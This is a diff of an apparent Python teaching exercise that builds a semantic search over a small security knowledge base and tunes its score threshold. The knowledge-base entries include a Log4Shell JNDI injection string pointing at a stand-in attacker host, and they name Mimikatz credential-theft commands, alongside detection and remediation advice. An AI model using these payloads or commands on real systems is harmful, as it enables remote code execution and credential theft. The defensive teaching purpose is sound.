@@ -18,77 +18,64 @@ print("=" * 60)
 print("  TASK 1: Index the Knowledge Base")
 print("=" * 60)
 
-# Security knowledge base — 6 documents covering different topics
-# Doc IDs and order are kept consistent with Lesson 4.4 (RAG) so the
-# learner sees the same KB structure across both lessons.
+# Security knowledge base: 6 documents covering different topics.
+# Only "text" is encoded; "title" and "id" come back with each result.
 KB = [
-    {
-        "id": "mimikatz",
-        "title": "Mimikatz Credential Theft",
-        "text": (
-            "Mimikatz extracts plaintext passwords, NTLM hashes, and Kerberos tickets from "
-            "Windows LSASS memory. Common techniques: sekurlsa::logonpasswords for plaintext "
-            "credentials, lsadump::dcsync for replicating AD credentials, and kerberos::golden "
-            "for forging Golden Tickets. Detection relies on monitoring LSASS memory access "
-            "by non-system processes using Sysmon Event ID 10. Mitigations include enabling "
-            "Windows Credential Guard and disabling WDigest authentication."
-        ),
-    },
     {
         "id": "log4shell",
         "title": "CVE-2021-44228 Log4Shell",
         "text": (
-            "Log4Shell is a critical remote code execution vulnerability in Apache Log4j2. "
-            "An attacker injects ${jndi:ldap://attacker.com/x} into any logged field such as "
-            "User-Agent or X-Forwarded-For. The JNDI lookup triggers remote class loading "
-            "without authentication. Remediation: upgrade to Log4j 2.17.1 or later. "
-            "Detection: monitor for outbound LDAP connections from application servers and "
-            "${jndi: patterns in web access logs."
+            "Critical RCE in Apache Log4j2. Attack vector: inject ${jndi:ldap://attacker/x} "
+            "into any logged field. No authentication required. Remediation: upgrade to 2.17.1+. "
+            "Detection: outbound LDAP from app servers, jndi patterns in HTTP headers and User-Agent."
         ),
     },
     {
-        "id": "ransomware",
+        "id": "mimikatz",
+        "title": "Mimikatz Credential Theft",
+        "text": (
+            "Extracts plaintext passwords and NTLM hashes from Windows LSASS memory. "
+            "Techniques: sekurlsa::logonpasswords, lsadump::dcsync, Golden Ticket attacks. "
+            "Detection: LSASS memory access by non-system processes (Sysmon Event 10). "
+            "Mitigations: Credential Guard, disable WDigest, Protected Users group."
+        ),
+    },
+    {
+        "id": "ransomware_response",
         "title": "Ransomware Incident Response Playbook",
         "text": (
             "Phase 1 (0-30 min): Confirm indicators, identify Patient Zero, assess blast radius. "
-            "Do NOT reboot affected machines. Phase 2 (30 min-2 hr): Isolate via VLAN segmentation "
-            "(not shutdown), disable compromised accounts, block C2 at perimeter firewall. "
-            "Phase 3 (2-24 hr): Remove persistence mechanisms, reset all credentials, patch the "
-            "initial access vector. Phase 4 (1-7 days): Restore from clean backups, prioritise "
-            "critical business systems, monitor for re-infection indicators."
+            "Phase 2: Isolate via VLAN, do NOT shutdown. Disable accounts, block C2 at perimeter. "
+            "Phase 3: Remove persistence, reset all credentials, patch initial access vector. "
+            "Phase 4: Restore from clean backups, prioritise critical systems, monitor for re-infection."
         ),
     },
     {
         "id": "lateral_movement",
         "title": "Lateral Movement Detection",
         "text": (
-            "Lateral movement is when attackers move from one compromised host to other systems "
-            "on the network. Common techniques include Pass-the-Hash, PsExec, WMI remote execution, "
-            "and SMB file sharing. Detection: monitor for unusual SMB connections between workstations, "
-            "logon type 3 events from unexpected sources, and service installations on remote hosts. "
-            "Tools: Microsoft ATA, CrowdStrike Falcon, or custom Sigma rules on SIEM."
+            "Detect lateral movement with: SMB authentication anomalies (Event 4624 type 3), "
+            "unusual RDP connections, PsExec or WMI remote execution, Pass-the-Hash indicators. "
+            "Baseline normal admin behaviour first. Alert on admin tools appearing on non-admin hosts."
         ),
     },
     {
         "id": "phishing",
-        "title": "Phishing Email Detection",
+        "title": "Phishing Email Analysis",
         "text": (
-            "Phishing emails trick users into revealing credentials or executing malware. "
-            "Indicators: sender domain mismatch, urgency language, suspicious attachments "
-            "(especially .docm, .xlsm, .iso, .lnk), and URL shorteners. Technical controls: "
-            "SPF, DKIM, and DMARC for email authentication. User training with simulated phishing "
-            "campaigns reduces click rates. Quarantine emails scoring above threshold."
+            "Identify phishing by checking: SPF/DKIM/DMARC alignment, sender domain age, "
+            "URL redirect chains, attachment hashes against VirusTotal. "
+            "Spear-phishing uses OSINT from LinkedIn and social media to target specific individuals."
         ),
     },
     {
         "id": "network_segmentation",
         "title": "Network Segmentation for Defence",
         "text": (
-            "Network segmentation divides a flat network into isolated zones to limit lateral "
-            "movement. Key zones: DMZ for public-facing services, internal for business systems, "
-            "OT/SCADA for operational technology, and management for admin access. Use VLANs and "
-            "firewall rules to enforce zone boundaries. Zero Trust architecture extends this by "
-            "verifying every connection regardless of network location."
+            "Segment networks to limit blast radius: DMZ for internet-facing services, "
+            "separate VLAN for OT/ICS systems, isolated network for domain controllers. "
+            "Implement zero-trust: verify every request, assume breach mentality. "
+            "Microsegmentation with host-based firewall rules prevents lateral movement."
         ),
     },
 ]
@@ -172,6 +159,10 @@ for query in queries:
     top_doc = results[0][1]["id"] if results else None
     print(f"  Top result: {top_doc}")
 
+# The right document is first for all three queries, but the ransomware playbook
+# wins by only 0.004. Its text never says "ransomware"; only its title does, and
+# the title is not encoded. Encoding title and text together raises it to 0.6208.
+
 
 # ============================================================
 #   TASK 4 (Bonus): Threshold filtering
@@ -180,24 +171,27 @@ print("\n" + "=" * 60)
 print("  TASK 4 (Bonus): Threshold Filtering")
 print("=" * 60)
 
-# With min_score filtering, irrelevant results are excluded entirely.
-# An out-of-scope query should return fewer (or zero) results above threshold.
-test_queries = [
-    ("how to detect LSASS memory access?", 0.5),
-    ("best pizza restaurants nearby", 0.5),     # out-of-scope query
-    ("ransomware incident first 30 minutes", 0.4),
+# With min_score filtering, results with a low score are dropped.
+# An out-of-scope query should return zero results, but a threshold that is
+# too strict also hides documents that do answer the question.
+threshold_queries = [
+    "what is network segmentation?",
+    "what should I do when ransomware hits?",
+    "best pizza restaurants nearby",     # out-of-scope query
 ]
+test_queries = [(query, threshold) for threshold in (0.4, 0.2) for query in threshold_queries]
 
 for query, threshold in test_queries:
-    results = search(query, top_k=3, min_score=threshold)
+    results = search(query, top_k=6, min_score=threshold)
     print(f"\nQuery: '{query}' (threshold={threshold})")
     if results:
         for score, doc in results:
             print(f"  {score:.4f} | {doc['title']}")
     else:
-        print("  No results above threshold -- query is outside knowledge base scope.")
+        print("  No results above threshold.")
 
-print("\nKey insight: threshold filtering prevents returning irrelevant results")
-print("when the query is outside the knowledge base's coverage area.")
+print("\nKey insight: 0.4 rejects the pizza question, but it also hides the right")
+print("ransomware playbook. 0.2 keeps the playbook and still rejects the pizza.")
+print("Pick the threshold by testing questions with known answers.")
 
 print("\n--- Exercise 3 complete. Lesson 2 done! ---")
